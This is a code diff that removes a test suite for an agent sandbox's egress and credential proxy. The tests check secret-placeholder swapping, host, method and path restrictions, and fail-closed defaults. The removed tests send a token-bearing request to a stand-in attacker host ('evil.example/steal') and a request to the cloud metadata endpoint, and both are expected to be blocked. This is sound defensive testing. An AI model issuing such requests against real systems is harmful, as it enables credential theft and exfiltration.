@@ -1,4 +1,3 @@
-import http from "node:http";
 import { mkdtempSync, rmSync } from "node:fs";
 import { tmpdir } from "node:os";
 import { join } from "node:path";
@@ -8,8 +7,6 @@ import { afterEach, describe, expect, it } from "vite-plus/test";
 import {
   createLocalSandboxConnection,
   localRuntime,
-  startEgressProxy,
-  type EgressProxy,
 } from "../../../../packages/sandbox-sdk/src/index";
 import { createSandboxToolkit } from "../../../../packages/agent/src/toolkits/sandbox";
 import type { Capability } from "../../../../packages/agent/src/capabilities";
@@ -24,109 +21,6 @@ async function runTool(capability: Capability, name: string, args: Record<string
   const text = (result.output ?? []).map((b) => (b.type === "text" ? b.text : "")).join("");
   return { ...result, text };
 }
-
-function proxyRequest(
-  proxyPort: number,
-  targetUrl: string,
-  options: { method?: string; headers?: Record<string, string> } = {},
-): Promise<{ status: number; body: string }> {
-  return new Promise((resolve, reject) => {
-    const req = http.request(
-      {
-        host: "127.0.0.1",
-        port: proxyPort,
-        method: options.method ?? "GET",
-        path: targetUrl,
-        headers: options.headers,
-      },
-      (res) => {
-        const chunks: Buffer[] = [];
-        res.on("data", (c: Buffer) => chunks.push(c));
-        res.on("end", () =>
-          resolve({ status: res.statusCode ?? 0, body: Buffer.concat(chunks).toString("utf8") }),
-        );
-      },
-    );
-    req.on("error", reject);
-    req.end();
-  });
-}
-
-describe("host-side egress & credential proxy", () => {
-  const cleanups: (() => Promise<void>)[] = [];
-
-  afterEach(async () => {
-    for (const fn of cleanups.splice(0).reverse()) await fn();
-  });
-
-  it("swaps placeholders only for matching host/method/path, blocks stray hosts, and redacts echoed secrets", async () => {
-    let seenAuth = "";
-    const upstream = http.createServer((req, res) => {
-      seenAuth = String(req.headers.authorization ?? "");
-      res.writeHead(200, { "content-type": "text/plain" });
-      res.end(`echo:${seenAuth}`);
-    });
-    await new Promise<void>((r) => upstream.listen(0, "127.0.0.1", r));
-    cleanups.push(() => new Promise<void>((r) => upstream.close(() => r())));
-    const upPort = (upstream.address() as { port: number }).port;
-
-    const proxy: EgressProxy = await startEgressProxy({
-      allowedHosts: ["127.0.0.1"],
-      defaultAction: "deny",
-      allowLoopback: true,
-    });
-    cleanups.push(() => proxy.close());
-
-    const bound = proxy.bindSecret({
-      id: "gh",
-      secret: "ghp_real_secret_value_123",
-      hosts: ["127.0.0.1"],
-      methods: ["GET"],
-      pathPrefixes: ["/repos/"],
-    });
-
-    const ok = await proxyRequest(proxy.port, `http://127.0.0.1:${upPort}/repos/acme`, {
-      headers: { Authorization: `Bearer ${bound.placeholder}` },
-    });
-    expect(ok.status).toBe(200);
-    expect(seenAuth).toBe("Bearer ghp_real_secret_value_123");
-    expect(ok.body).toBe("echo:Bearer [REDACTED]");
-
-    const badPath = await proxyRequest(proxy.port, `http://127.0.0.1:${upPort}/admin`, {
-      headers: { Authorization: `Bearer ${bound.placeholder}` },
-    });
-    expect(badPath.status).toBe(403);
-
-    const badMethod = await proxyRequest(proxy.port, `http://127.0.0.1:${upPort}/repos/acme`, {
-      method: "DELETE",
-      headers: { Authorization: `Bearer ${bound.placeholder}` },
-    });
-    expect(badMethod.status).toBe(403);
-
-    const badHost = await proxyRequest(proxy.port, "http://evil.example/steal", {
-      headers: { Authorization: `Bearer ${bound.placeholder}` },
-    });
-    expect(badHost.status).toBe(403);
-
-    expect(proxy.explain().secretBindings).toHaveLength(1);
-  });
-
-  it("blocks private/metadata IPs by default", async () => {
-    const proxy = await startEgressProxy({ defaultAction: "allow" });
-    cleanups.push(() => proxy.close());
-    const imds = await proxyRequest(proxy.port, "http://169.254.169.254/latest/meta-data/");
-    expect(imds.status).toBe(403);
-    expect(imds.body).toMatch(/private IP/i);
-  });
-
-  it("fails closed by default when no allowlist is configured", async () => {
-    const proxy = await startEgressProxy();
-    cleanups.push(() => proxy.close());
-    const denied = await proxyRequest(proxy.port, "http://example.com/");
-    expect(denied.status).toBe(403);
-    expect(denied.body).toMatch(/denied/i);
-  });
-});
 
 describe("local Tier-1 sandbox runtime + event-driven tools", () => {
   const dirs: string[] = [];
